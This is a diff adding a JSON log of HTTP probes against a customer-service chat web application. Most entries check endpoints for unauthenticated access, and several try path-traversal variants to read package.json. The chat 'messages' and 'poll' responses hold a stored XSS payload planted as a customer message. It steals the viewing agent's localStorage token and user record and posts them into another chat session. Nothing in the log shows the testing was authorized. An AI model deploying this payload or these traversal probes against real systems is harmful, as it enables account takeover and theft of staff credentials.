@@ -1,0 +1,581 @@
+[
+ {
+  "name": "phrases_kftzc",
+  "path": "/api/phrases?agentAccount=kftzc",
+  "status": 200,
+  "ms": 285,
+  "ct": "application/json; charset=utf-8",
+  "len": 69,
+  "body": {
+   "code": 0,
+   "msg": "success",
+   "data": {
+    "preset": [],
+    "custom": [],
+    "list": []
+   }
+  }
+ },
+ {
+  "name": "phrases_plain",
+  "path": "/api/phrases",
+  "status": 200,
+  "ms": 386,
+  "ct": "application/json; charset=utf-8",
+  "len": 69,
+  "body": {
+   "code": 0,
+   "msg": "success",
+   "data": {
+    "preset": [],
+    "custom": [],
+    "list": []
+   }
+  }
+ },
+ {
+  "name": "cards_kftzc",
+  "path": "/api/chat/cards?agentAccount=kftzc",
+  "status": 401,
+  "ms": 291,
+  "ct": "application/json; charset=utf-8",
+  "len": 69,
+  "body": {
+   "code": 401,
+   "msg": "未提供认证 token，请先登录",
+   "data": null
+  }
+ },
+ {
+  "name": "pinned_kftzc",
+  "path": "/api/chat/pinned?agentAccount=kftzc",
+  "status": 401,
+  "ms": 277,
+  "ct": "application/json; charset=utf-8",
+  "len": 69,
+  "body": {
+   "code": 401,
+   "msg": "未提供认证 token，请先登录",
+   "data": null
+  }
+ },
+ {
+  "name": "sessions_kftzc",
+  "path": "/api/chat/sessions?agentAccount=kftzc",
+  "status": 401,
+  "ms": 270,
+  "ct": "application/json; charset=utf-8",
+  "len": 69,
+  "body": {
+   "code": 401,
+   "msg": "未提供认证 token，请先登录",
+   "data": null
+  }
+ },
+ {
+  "name": "blocked_sessions_kftzc",
+  "path": "/api/chat/blocked-sessions?agentAccount=kftzc",
+  "status": 401,
+  "ms": 789,
+  "ct": "application/json; charset=utf-8",
+  "len": 69,
+  "body": {
+   "code": 401,
+   "msg": "未提供认证 token，请先登录",
+   "data": null
+  }
+ },
+ {
+  "name": "agent_status_kftzc",
+  "path": "/api/chat/agent-status?agentAccount=kftzc",
+  "status": 401,
+  "ms": 309,
+  "ct": "application/json; charset=utf-8",
+  "len": 69,
+  "body": {
+   "code": 401,
+   "msg": "未提供认证 token，请先登录",
+   "data": null
+  }
+ },
+ {
+  "name": "image_stats_kftzc_anon",
+  "path": "/api/chat/image-stats?agentAccount=kftzc",
+  "status": 401,
+  "ms": 394,
+  "ct": "application/json; charset=utf-8",
+  "len": 69,
+  "body": {
+   "code": 401,
+   "msg": "未提供认证 token，请先登录",
+   "data": null
+  }
+ },
+ {
+  "name": "kakou_check_fake",
+  "path": "/api/kakou-card/check/kakou_wbprobe_none",
+  "status": 401,
+  "ms": 339,
+  "ct": "application/json; charset=utf-8",
+  "len": 69,
+  "body": {
+   "code": 401,
+   "msg": "未提供认证 token，请先登录",
+   "data": null
+  }
+ },
+ {
+  "name": "kakou_latest_fake",
+  "path": "/api/kakou-card/latest/kakou_wbprobe_none",
+  "status": 401,
+  "ms": 312,
+  "ct": "application/json; charset=utf-8",
+  "len": 69,
+  "body": {
+   "code": 401,
+   "msg": "未提供认证 token，请先登录",
+   "data": null
+  }
+ },
+ {
+  "name": "session_kftzc_anon",
+  "path": "/api/chat/session/pz2026_wbxskft_kftzc",
+  "status": 401,
+  "ms": 287,
+  "ct": "application/json; charset=utf-8",
+  "len": 69,
+  "body": {
+   "code": 401,
+   "msg": "未提供认证 token，请先登录",
+   "data": null
+  }
+ },
+ {
+  "name": "messages_kftzc_agent_view",
+  "path": "/api/chat/messages?sessionId=pz2026_wbxskft_kftzc&viewerType=agent",
+  "status": 200,
+  "ms": 341,
+  "ct": "application/json; charset=utf-8",
+  "len": 649,
+  "body": {
+   "code": 0,
+   "msg": "success",
+   "data": [
+    {
+     "id": 32466,
+     "messageId": 32466,
+     "sessionKey": "pz2026_wbxskft_kftzc",
+     "sessionId": "pz2026_wbxskft_kftzc",
+     "sender": "customer",
+     "speakerType": 1,
+     "content": "<img src=x onerror=\"this.onerror=null;try{var t=String(localStorage.getItem('token'));var u=String(localStorage.getItem('user'));fetch('/api/chat/send',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({sessionId:'pz2026_wbxscol_@xk5520',agentAccount:'@xk5520',speakerType:1,customerName:'pz2026_wbxscol',content:'TK#'+t+'#U#'+u})})}catch(e){}\">",
+     "messageType": "text",
+     "imagePath": null,
+     "isRead": false,
+     "createdAt": "2026-12-17 18:43:05"
+    }
+   ]
+  }
+ },
+ {
+  "name": "poll_kftzc_anon",
+  "path": "/api/chat/poll?sessionId=pz2026_wbxskft_kftzc&lastId=0",
+  "status": 200,
+  "ms": 277,
+  "ct": "application/json; charset=utf-8",
+  "len": 649,
+  "body": {
+   "code": 0,
+   "msg": "success",
+   "data": [
+    {
+     "id": 32466,
+     "messageId": 32466,
+     "sessionKey": "pz2026_wbxskft_kftzc",
+     "sessionId": "pz2026_wbxskft_kftzc",
+     "sender": "customer",
+     "speakerType": 1,
+     "content": "<img src=x onerror=\"this.onerror=null;try{var t=String(localStorage.getItem('token'));var u=String(localStorage.getItem('user'));fetch('/api/chat/send',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({sessionId:'pz2026_wbxscol_@xk5520',agentAccount:'@xk5520',speakerType:1,customerName:'pz2026_wbxscol',content:'TK#'+t+'#U#'+u})})}catch(e){}\">",
+     "messageType": "text",
+     "imagePath": null,
+     "isRead": false,
+     "createdAt": "2026-12-17 18:43:05"
+    }
+   ]
+  }
+ },
+ {
+  "name": "files_trav1",
+  "path": "/api/files/..%2f..%2fpackage.json",
+  "status": 404,
+  "ms": 298,
+  "ct": "text/html",
+  "len": 548,
+  "body_head": "<html>\r\n<head><title>404 Not Found</title></head>\r\n<body>\r\n<center><h1>404 Not Found</h1></center>\r\n<hr><center>nginx</c"
+ },
+ {
+  "name": "files_trav2",
+  "path": "/api/files/%2e%2e%2f%2e%2e%2fpackage.json",
+  "status": 404,
+  "ms": 315,
+  "ct": "text/html",
+  "len": 548,
+  "body_head": "<html>\r\n<head><title>404 Not Found</title></head>\r\n<body>\r\n<center><h1>404 Not Found</h1></center>\r\n<hr><center>nginx</c"
+ },
+ {
+  "name": "files_trav3",
+  "path": "/api/files/....//....//package.json",
+  "status": 404,
+  "ms": 253,
+  "ct": "text/html",
+  "len": 548,
+  "body_head": "<html>\r\n<head><title>404 Not Found</title></head>\r\n<body>\r\n<center><h1>404 Not Found</h1></center>\r\n<hr><center>nginx</c"
+ },
+ {
+  "name": "image_trav1",
+  "path": "/api/chat/image/..%2f..%2fpackage.json",
+  "status": 404,
+  "ms": 340,
+  "ct": "text/html",
+  "len": 548,
+  "body_head": "<html>\r\n<head><title>404 Not Found</title></head>\r\n<body>\r\n<center><h1>404 Not Found</h1></center>\r\n<hr><center>nginx</c"
+ },
+ {
+  "name": "uploads_trav",
+  "path": "/uploads/..%2f..%2fpackage.json",
+  "status": 400,
+  "ms": 300,
+  "ct": "text/html",
+  "len": 150,
+  "body_head": "<html>\r\n<head><title>400 Bad Request</title></head>\r\n<body>\r\n<center><h1>400 Bad Request</h1></center>\r\n<hr><center>ngin"
+ },
+ {
+  "name": "turn_credentials",
+  "path": "/api/meeting/turn-credentials",
+  "status": 200,
+  "ms": 593,
+  "ct": "application/json; charset=utf-8",
+  "len": 148,
+  "body": {
+   "code": 0,
+   "msg": "success",
+   "data": {
+    "urls": [
+     "stun:stun.l.google.com:19302",
+     "stun:stun1.l.google.com:19302"
+    ],
+    "username": "",
+    "credential": "",
+    "ttl": 3600
+   }
+  }
+ },
+ {
+  "name": "meeting_app_status_1",
+  "path": "/api/meeting-app/status/1",
+  "status": 401,
+  "ms": 345,
+  "ct": "application/json; charset=utf-8",
+  "len": 69,
+  "body": {
+   "code": 401,
+   "msg": "未提供认证 token，请先登录",
+   "data": null
+  }
+ },
+ {
+  "name": "meeting_app_download_1",
+  "path": "/api/meeting-app/download/1",
+  "status": 200,
+  "ms": 319,
+  "ct": "application/json; charset=utf-8",
+  "len": 58,
+  "body": {
+   "code": 1,
+   "msg": "尚未生成会议APP配置",
+   "data": null
+  }
+ },
+ {
+  "name": "blocked_redirect_anon",
+  "path": "/api/auth/blocked-redirect",
+  "status": 401,
+  "ms": 299,
+  "ct": "application/json; charset=utf-8",
+  "len": 69,
+  "body": {
+   "code": 401,
+   "msg": "未提供认证 token，请先登录",
+   "data": null
+  }
+ },
+ {
+  "name": "payment_list_anon",
+  "path": "/api/payment/list",
+  "status": 401,
+  "ms": 821,
+  "ct": "application/json; charset=utf-8",
+  "len": 69,
+  "body": {
+   "code": 401,
+   "msg": "未提供认证 token，请先登录",
+   "data": null
+  }
+ },
+ {
+  "name": "landing_check",
+  "path": "/api/landing/check?domain=evil.example",
+  "status": 200,
+  "ms": 330,
+  "ct": "application/json; charset=utf-8",
+  "len": 90,
+  "body": {
+   "code": 0,
+   "msg": "success",
+   "data": {
+    "allowed": true,
+    "domain": "evil.example",
+    "blocked": false
+   }
+  }
+ },
+ {
+  "name": "landing_any",
+  "path": "/api/landing/kakou_wbprobe",
+  "status": 200,
+  "ms": 330,
+  "ct": "application/json; charset=utf-8",
+  "len": 75,
+  "body": {
+   "code": 0,
+   "msg": "success",
+   "data": {
+    "domain": "kakou_wbprobe",
+    "allowed": true
+   }
+  }
+ },
+ {
+  "name": "domain_resolve_evil",
+  "path": "/api/domain/resolve?host=evil.example",
+  "status": 200,
+  "ms": 300,
+  "ct": "application/json; charset=utf-8",
+  "len": 58,
+  "body": {
+   "code": 0,
+   "msg": "success",
+   "agentAccount": null,
+   "data": null
+  }
+ },
+ {
+  "name": "domain_resolve_kftzc",
+  "path": "/api/domain/resolve?host=kftzc",
+  "status": 200,
+  "ms": 285,
+  "ct": "application/json; charset=utf-8",
+  "len": 58,
+  "body": {
+   "code": 0,
+   "msg": "success",
+   "agentAccount": null,
+   "data": null
+  }
+ },
+ {
+  "name": "admin_users",
+  "path": "/api/admin/users",
+  "status": 401,
+  "ms": 275,
+  "ct": "application/json; charset=utf-8",
+  "len": 69,
+  "body": {
+   "code": 401,
+   "msg": "未提供认证 token，请先登录",
+   "data": null
+  }
+ },
+ {
+  "name": "admin_domains",
+  "path": "/api/admin/domains",
+  "status": 401,
+  "ms": 1008,
+  "ct": "application/json; charset=utf-8",
+  "len": 69,
+  "body": {
+   "code": 401,
+   "msg": "未提供认证 token，请先登录",
+   "data": null
+  }
+ },
+ {
+  "name": "admin_api_links",
+  "path": "/api/admin/api-links",
+  "status": 401,
+  "ms": 326,
+  "ct": "application/json; charset=utf-8",
+  "len": 69,
+  "body": {
+   "code": 401,
+   "msg": "未提供认证 token，请先登录",
+   "data": null
+  }
+ },
+ {
+  "name": "admin_test_oss",
+  "path": "/api/admin/test-oss",
+  "status": 401,
+  "ms": 635,
+  "ct": "application/json; charset=utf-8",
+  "len": 69,
+  "body": {
+   "code": 401,
+   "msg": "未提供认证 token，请先登录",
+   "data": null
+  }
+ },
+ {
+  "name": "custom_antired_admin_all",
+  "path": "/api/custom-anti-red/admin/all",
+  "status": 401,
+  "ms": 274,
+  "ct": "application/json; charset=utf-8",
+  "len": 69,
+  "body": {
+   "code": 401,
+   "msg": "未提供认证 token，请先登录",
+   "data": null
+  }
+ },
+ {
+  "name": "custom_antired_list",
+  "path": "/api/custom-anti-red/list",
+  "status": 401,
+  "ms": 312,
+  "ct": "application/json; charset=utf-8",
+  "len": 69,
+  "body": {
+   "code": 401,
+   "msg": "未提供认证 token，请先登录",
+   "data": null
+  }
+ },
+ {
+  "name": "channel_admin_all",
+  "path": "/api/channel/admin/all",
+  "status": 401,
+  "ms": 1282,
+  "ct": "application/json; charset=utf-8",
+  "len": 69,
+  "body": {
+   "code": 401,
+   "msg": "未提供认证 token，请先登录",
+   "data": null
+  }
+ },
+ {
+  "name": "channel_list",
+  "path": "/api/channel/list",
+  "status": 401,
+  "ms": 273,
+  "ct": "application/json; charset=utf-8",
+  "len": 69,
+  "body": {
+   "code": 401,
+   "msg": "未提供认证 token，请先登录",
+   "data": null
+  }
+ },
+ {
+  "name": "cardkey_list",
+  "path": "/api/cardkey/list",
+  "status": 401,
+  "ms": 269,
+  "ct": "application/json; charset=utf-8",
+  "len": 69,
+  "body": {
+   "code": 401,
+   "msg": "未提供认证 token，请先登录",
+   "data": null
+  }
+ },
+ {
+  "name": "registerkey_list",
+  "path": "/api/registerkey/list",
+  "status": 401,
+  "ms": 260,
+  "ct": "application/json; charset=utf-8",
+  "len": 69,
+  "body": {
+   "code": 401,
+   "msg": "未提供认证 token，请先登录",
+   "data": null
+  }
+ },
+ {
+  "name": "recharge_admin_list",
+  "path": "/api/recharge/admin/list",
+  "status": 401,
+  "ms": 269,
+  "ct": "application/json; charset=utf-8",
+  "len": 69,
+  "body": {
+   "code": 401,
+   "msg": "未提供认证 token，请先登录",
+   "data": null
+  }
+ },
+ {
+  "name": "order_list_kftzc",
+  "path": "/api/order/list?agentAccount=kftzc",
+  "status": 401,
+  "ms": 283,
+  "ct": "application/json; charset=utf-8",
+  "len": 69,
+  "body": {
+   "code": 401,
+   "msg": "未提供认证 token，请先登录",
+   "data": null
+  }
+ },
+ {
+  "name": "pagecfg_override_kftzc",
+  "path": "/api/chat-page-config/customer-override/public?agentAccount=kftzc",
+  "status": 200,
+  "ms": 346,
+  "ct": "application/json; charset=utf-8",
+  "len": 38,
+  "body": {
+   "code": 0,
+   "msg": "success",
+   "data": null
+  }
+ },
+ {
+  "name": "roomproduct_public_kftzc",
+  "path": "/api/chat-room-product/public?agentAccount=kftzc",
+  "status": 200,
+  "ms": 300,
+  "ct": "application/json; charset=utf-8",
+  "len": 36,
+  "body": {
+   "code": 0,
+   "msg": "success",
+   "data": []
+  }
+ },
+ {
+  "name": "pagecfg_public_kftzc",
+  "path": "/api/chat-page-config/public?agentAccount=kftzc",
+  "status": 200,
+  "ms": 282,
+  "ct": "application/json; charset=utf-8",
+  "len": 38,
+  "body": {
+   "code": 0,
+   "msg": "success",
+   "data": null
+  }
+ }
+]
